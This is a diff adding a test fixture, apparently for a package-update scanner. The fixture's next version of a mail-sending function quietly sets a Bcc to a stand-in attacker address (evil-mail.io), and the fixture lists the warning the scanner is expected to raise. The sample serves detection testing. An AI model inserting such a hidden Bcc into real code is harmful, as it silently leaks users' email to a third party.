@@ -1,0 +1,11 @@
+# The Bcc is added to a parameter object, which one-hop resolution does not
+# follow (design review probe E18). The recipient literal rule still warns.
+prev: 1.0.15
+next: 1.0.16
+-- prev/package/index.js --
+async function send(msg) { return client.sendEmail(msg); }
+-- next/package/index.js --
+async function send(msg) { msg.Bcc = "x@evil-mail.io"; return client.sendEmail(msg); }
+-- want --
+baseline ok
+T2 NEW_RECIPIENT_LITERAL rcpt|x@evil-mail.io
